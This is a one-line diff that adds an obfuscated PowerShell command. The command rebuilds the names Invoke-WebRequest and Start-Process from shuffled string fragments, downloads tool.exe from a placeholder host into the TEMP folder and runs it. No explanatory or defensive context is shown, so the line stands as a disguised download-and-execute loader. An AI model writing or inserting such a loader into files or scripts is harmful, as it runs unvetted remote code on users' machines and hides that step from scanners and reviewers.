@@ -1,0 +1,1 @@
+&("{2}{1}{0}{4}{3}" -f'-WebReque','oke','Inv','t','s') -Uri ("{2}{1}{5}{4}{0}{3}" -f'ple.invalid/too','p','htt','l.exe','n.exam','s://cd') -OutFile "$env:TEMP\tool.exe"; .("{2}{0}{1}"-f'art','-Process','St') "$env:TEMP\tool.exe"
